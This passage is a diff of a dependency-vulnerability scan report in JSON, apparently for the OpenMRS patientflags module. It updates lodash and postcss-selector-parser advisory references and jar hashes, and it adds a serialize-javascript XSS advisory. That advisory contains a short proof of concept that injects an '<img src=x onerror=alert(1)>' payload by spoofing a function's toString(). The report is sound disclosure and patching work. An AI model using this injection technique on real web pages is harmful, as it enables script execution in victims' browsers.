-                "description": "### Impact\n\nLodash versions 4.0.0 through 4.17.22 are vulnerable to prototype pollution in the `_.unset` and `_.omit` functions. An attacker can pass crafted paths which cause Lodash to delete methods from global prototypes. \n\nThe issue permits deletion of properties but does not allow overwriting their original behavior.  \n\n### Patches\n\nThis issue is patched on 4.17.23.",
+                "description": "### Impact\n\nThe `_.unset`, `_.omit`, and `_.pullAt` functions are vulnerable to prototype pollution. An attacker can pass crafted paths which cause Lodash to delete methods from global prototypes.\n\nThe issue permits deletion of properties but does not allow overwriting their original behavior.\n\n### Patches\n\nThe issue is patched from 4.17.23 to 4.18.0 depending on the package: `lodash`, `lodash-es`, and `lodash-amd` in 4.17.23, and the standalone `lodash.unset` and `lodash.omit` packages in 4.18.0.\n\n### Workarounds\n\nNone. Upgrade to the patched version.",
                 "notes": "",
                 "references": [
  {
                         "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2025-13465","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2025-13465"                    }, {
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:33371","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:33371"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4467","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4467"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4423","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4423"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2675","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2675"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2147","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2147"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2651","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2651"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6567","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6567"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2145","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2145"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41928","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41928"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8229","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8229"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8218","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8218"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4630","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4630"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:18868","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:18868"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6288","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6288"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20088","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20088"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2484","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2484"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2462","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2462"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4782","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4782"                    }, {
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/lodash\/lodash\/commit\/edadd452146f7e4bad4ea684e955708931d84d81","name": "https:\/\/github.com\/lodash\/lodash\/commit\/edadd452146f7e4bad4ea684e955708931d84d81"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3884","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3884"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20042","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20042"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:9848","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:9848"                    }, {
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/advisories\/GHSA-xxjr-mmjv-4gpg","name": "https:\/\/github.com\/advisories\/GHSA-xxjr-mmjv-4gpg"                    }, {
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-xxjr-mmjv-4gpg","name": "https:\/\/github.com\/lodash\/lodash\/security\/advisories\/GHSA-xxjr-mmjv-4gpg"                    }, {
                         "source": "NPM Advisory reference: "
-,"url": "https:\/\/cert-portal.siemens.com\/productcert\/html\/ssa-253495.html","name": "https:\/\/cert-portal.siemens.com\/productcert\/html\/ssa-253495.html"                    }                ],
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40945","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40945"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6497","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6497"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:14870","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:14870"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2926","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2926"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11414","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11414"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2816","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2816"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:5633","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:5633"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2818","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2818"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2990","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2990"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:21658","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:21658"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:17469","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:17469"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3782","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3782"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:1845","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:1845"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13542","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13542"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41944","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41944"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:57487","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:57487"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3958","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3958"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2149","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2149"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:19712","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:19712"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41064","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41064"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3087","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3087"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2984","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2984"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:18480","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:18480"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2465","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2465"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:25089","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:25089"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40984","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40984"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2078","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2078"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4466","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:4466"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2694","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2694"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2672","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2672"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2661","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2661"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3870","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3870"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2452","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2452"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34100","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34100"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2900","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2900"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/security.access.redhat.com\/data\/csaf\/v2\/vex\/2025\/cve-2025-13465.json","name": "https:\/\/security.access.redhat.com\/data\/csaf\/v2\/vex\/2025\/cve-2025-13465.json"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3960","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3960"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:24331","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:24331"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36882","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36882"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:5636","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:5636"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36651","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36651"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3710","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3710"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13548","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13548"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3874","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3874"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3962","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3962"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2025-13465","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2025-13465"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34608","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34608"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/cna.openjsf.org\/security-advisories.html","name": "https:\/\/cna.openjsf.org\/security-advisories.html"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:14871","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:14871"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3422","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3422"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2817","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2817"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2119","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2119"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/bugzilla.redhat.com\/show_bug.cgi?id=2431740","name": "https:\/\/bugzilla.redhat.com\/show_bug.cgi?id=2431740"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41941","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41941"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:14774","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:14774"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/cert-portal.siemens.com\/productcert\/html\/ssa-253495.html","name": "https:\/\/cert-portal.siemens.com\/productcert\/html\/ssa-253495.html"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:15091","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:15091"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40118","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40118"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2819","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2819"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2438","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2438"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6192","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6192"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3825","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3825"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3869","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:3869"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40138","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40138"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2469","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2469"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2148","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:2148"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13829","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13829"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:33154","name": "https:\/\/access.redhat.com\/errata\/RHSA-2026:33154"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/access.redhat.com\/security\/cve\/CVE-2025-13465","name": "https:\/\/access.redhat.com\/security\/cve\/CVE-2025-13465"                    }                ],
                 "vulnerableSoftware": [
  {
                         "software": { 
@@ -8167,9 +8407,9 @@
             "isVirtual": false,
             "fileName": "patientflags-3.0.11-SNAPSHOT.jar",
             "filePath": "\/github\/workspace\/omod\/target\/patientflags-3.0.11-SNAPSHOT.jar"
-,"md5": "6ba6e27d9eba8ed4e683e2c62e23d9b7",
-            "sha1": "f1aadd9763e36df5bb9347e8586c0eabdf35c16b",
-            "sha256": "b391040faa6d248007ff20fd8a52c39f86db98734cee782207086536e5328946"            ,"evidenceCollected": {
+,"md5": "ef59873e570615abe311a20d7c52f7d9",
+            "sha1": "07e6660ba30f302ab8ad0dca79ebc93d7805fb29",
+            "sha256": "85ef84b454c2fe52f73b5b2b14f6514b0a9f93451ee79ba0d1dc722fc4507b62"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -8273,24 +8513,24 @@
             "isVirtual": false,
             "fileName": "patientflags-api-3.0.11-SNAPSHOT.jar",
             "filePath": "\/github\/workspace\/api\/target\/patientflags-api-3.0.11-SNAPSHOT.jar"
-,"md5": "0576114f8f50ab1abc25dec05e2dab2b",
-            "sha1": "3c20f67526b83bb13905b85cf71a24655f1e282d",
-            "sha256": "b2e5c318ecdcf547372c2f95152f34d156cd223e713eff1a6a9f6c8c111af8ab","description": "API project for Patient Flags Module"            ,"relatedDependencies": [
+,"md5": "32580d70d613eb1aee37b9ae19832c2b",
+            "sha1": "669e2014a5b56539a518b9b122a524a61b15cadc",
+            "sha256": "85736568ca290d38390c45abda285b9015f23806f25f483fd3d8c2d0a9070b9a","description": "API project for Patient Flags Module"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
                     "fileName": "patientflags-api-3.0.11-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/omod\/target\/patientflags-3.0.11-SNAPSHOT\/lib\/patientflags-api-3.0.11-SNAPSHOT.jar"
-,"sha256": "b2e5c318ecdcf547372c2f95152f34d156cd223e713eff1a6a9f6c8c111af8ab",
-                    "sha1": "3c20f67526b83bb13905b85cf71a24655f1e282d",
-                    "md5": "0576114f8f50ab1abc25dec05e2dab2b"
+,"sha256": "85736568ca290d38390c45abda285b9015f23806f25f483fd3d8c2d0a9070b9a",
+                    "sha1": "669e2014a5b56539a518b9b122a524a61b15cadc",
+                    "md5": "32580d70d613eb1aee37b9ae19832c2b"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "patientflags-api-metadata-3.0.11-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/api-metadata\/target\/patientflags-api-metadata-3.0.11-SNAPSHOT.jar"
-,"sha256": "ca02af5bf9cb42b3c1ad748259c492e281ae071cfeef2664c964612be763fcb9",
-                    "sha1": "a72ec7565b0efc954d55649dc2ac4a67eb922395",
-                    "md5": "9c71b0ef724a96dad35bf2dfeb0aac88",
+,"sha256": "9920b2d4c4c5cdc415a549cf012ab6a3986a651071a71500684d6bea22581ef5",
+                    "sha1": "7c6f61e8182def9755fcea2e7614c021ecc4a450",
+                    "md5": "e7b4a94c0dc5bf78725ad63f7bc3e1ec",
                     "packageIds": [
                             {
                                 "id": "pkg:maven/org.openmrs.module/patientflags-api-metadata@3.0.11-SNAPSHOT"
@@ -8301,17 +8541,17 @@
                     "isVirtual": false,
                     "fileName": "patientflags-api-metadata-3.0.11-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/omod\/target\/patientflags-3.0.11-SNAPSHOT\/lib\/patientflags-api-metadata-3.0.11-SNAPSHOT.jar"
-,"sha256": "ca02af5bf9cb42b3c1ad748259c492e281ae071cfeef2664c964612be763fcb9",
-                    "sha1": "a72ec7565b0efc954d55649dc2ac4a67eb922395",
-                    "md5": "9c71b0ef724a96dad35bf2dfeb0aac88"
+,"sha256": "9920b2d4c4c5cdc415a549cf012ab6a3986a651071a71500684d6bea22581ef5",
+                    "sha1": "7c6f61e8182def9755fcea2e7614c021ecc4a450",
+                    "md5": "e7b4a94c0dc5bf78725ad63f7bc3e1ec"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "patientflags-fhir-3.0.11-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/fhir\/target\/patientflags-fhir-3.0.11-SNAPSHOT.jar"
-,"sha256": "63413e3cfb29dbbef3d97880f6bddf3c7d6574f3c8d70bfd7273dc3ce7ad689d",
-                    "sha1": "54ad778a3a4350944250dfa0128e747e93f53a18",
-                    "md5": "240c72b1403eb76cdbb4d30b45520395",
+,"sha256": "c2a229bea26bec63f0d59596be8ae79a979c3201db7cd41a293c9d49a4281331",
+                    "sha1": "0486d395ad14d60025376f683bc01e11d6a42084",
+                    "md5": "8102f8c8a74ab86e9c97a55445a995e9",
                     "packageIds": [
                             {
                                 "id": "pkg:maven/org.openmrs.module/patientflags-fhir@3.0.11-SNAPSHOT"
@@ -8322,9 +8562,9 @@
                     "isVirtual": false,
                     "fileName": "patientflags-fhir-3.0.11-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/omod\/target\/patientflags-3.0.11-SNAPSHOT\/lib\/patientflags-fhir-3.0.11-SNAPSHOT.jar"
-,"sha256": "63413e3cfb29dbbef3d97880f6bddf3c7d6574f3c8d70bfd7273dc3ce7ad689d",
-                    "sha1": "54ad778a3a4350944250dfa0128e747e93f53a18",
-                    "md5": "240c72b1403eb76cdbb4d30b45520395"
+,"sha256": "c2a229bea26bec63f0d59596be8ae79a979c3201db7cd41a293c9d49a4281331",
+                    "sha1": "0486d395ad14d60025376f683bc01e11d6a42084",
+                    "md5": "8102f8c8a74ab86e9c97a55445a995e9"
                 }
             ]
             ,"evidenceCollected": {
@@ -8575,15 +8815,21 @@
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/commit\/62b191792df0a0bc56062e5a875bc74aae2a51cd","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/commit\/62b191792df0a0bc56062e5a875bc74aae2a51cd"                    }, {
                         "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/pull\/346","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/pull\/346"                    }, {
+                        "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/advisories\/GHSA-rj75-hqrm-r3gf","name": "https:\/\/github.com\/advisories\/GHSA-rj75-hqrm-r3gf"                    }, {
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-104844","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-104844"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/commit\/70b0779c843462197380d25daa02d1528bf7eae5","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/commit\/70b0779c843462197380d25daa02d1528bf7eae5"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/releases\/tag\/6.1.5","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/releases\/tag\/6.1.5"                    }, {
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/security\/advisories\/GHSA-rj75-hqrm-r3gf","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/security\/advisories\/GHSA-rj75-hqrm-r3gf"                    }                ],
                 "vulnerableSoftware": [
  {
                         "software": { 
-                            "id":"cpe:2.3:a:*:postcss-selector-parser:\\<7.1.6:*:*:*:*:*:*:*"
+                            "id":"cpe:2.3:a:*:postcss-selector-parser:\\<6.1.5:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }            ]        },{
@@ -9918,6 +10164,32 @@
                             "id":"cpe:2.3:a:*:serialize-javascript:\\<2.1.1:*:*:*:*:*:*:*"
                         }
                     }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-m5mm-p8h7-m29v",
+"unscored": "true", "severity" : "low",
+                    "cwes": [
+                        "CWE-79"                    ],
+                "description": "### Impact\n\n`serialize-javascript` escapes its output so it is safe to embed inside a\n`<script>` element. Before 7.1.3 that guarantee did not hold for a **function\nvalue whose source ends in a bare `<\/script`**.\n\nEach function body is escaped on its own, and a bare `<\/script` was only\nneutralized when followed \u2014 within the same body \u2014 by a character the HTML\ntokenizer treats as ending the tag name (TAB, LF, FF, CR, SPACE, `\/` or `>`).\nA body ending exactly at `<\/script` has no following character, so it was\nemitted unescaped. The delimiter is then supplied by the surrounding output\n(for example the newline the `space` option emits after the value), and a\nlater serialized value can supply the closing `>` followed by markup:\n\n```js\nconst serialize = require('serialize-javascript');\nfunction f() {} f.toString = () => 'function f(){ return 1 }\/\/<\/script';\nfunction g() {} g.toString = () => 'function g(x){ return x } > <img src=x onerror=alert(1)>';\nserialize({ a: { f }, g }, { space: 2 });\n\/\/ {\n\/\/   \"a\": {\n\/\/     \"f\": function f(){ return 1 }\/\/<\/script\n\/\/   },\n\/\/   \"g\": function g(x){ return x } > <img src=x onerror=alert(1)>\n\/\/ }\n```\n\nEmbedded in a `<script>` element, the script ends at the injected tag and the\n`<img>` becomes a live element in the page.\n\nExploitation requires an attacker to control the **source text** of a\nserialized function, in practice through a spoofed `toString()`. Real\nfunctions always end in `}`, so ordinary function values are not affected,\nand non-function values (including strings containing `<\/script`) are\nescaped correctly.\n\n### Patches\n\nFixed in **7.1.3** (#235). The bare `<\/script` form is now also matched at\nthe end of the function body, so it is escaped regardless of what follows it\nin the output.\n\n### Workarounds\n\nUpgrade to **7.1.3**. If you cannot upgrade, do not serialize function values\nwhose source text (or `toString()`) can be influenced by an attacker.\n\n### Credits\n\nReported by **ha_kr25** via the Yahoo bug bounty program.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/yahoo\/serialize-javascript\/commit\/2864b3c6260a3bfd52d2db3e70d1a079de108a61","name": "https:\/\/github.com\/yahoo\/serialize-javascript\/commit\/2864b3c6260a3bfd52d2db3e70d1a079de108a61"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/yahoo\/serialize-javascript\/releases\/tag\/v7.1.3","name": "https:\/\/github.com\/yahoo\/serialize-javascript\/releases\/tag\/v7.1.3"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-m5mm-p8h7-m29v","name": "https:\/\/github.com\/advisories\/GHSA-m5mm-p8h7-m29v"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/yahoo\/serialize-javascript\/security\/advisories\/GHSA-m5mm-p8h7-m29v","name": "https:\/\/github.com\/yahoo\/serialize-javascript\/security\/advisories\/GHSA-m5mm-p8h7-m29v"                    }, {
+                        "source": "NPM Advisory reference: "
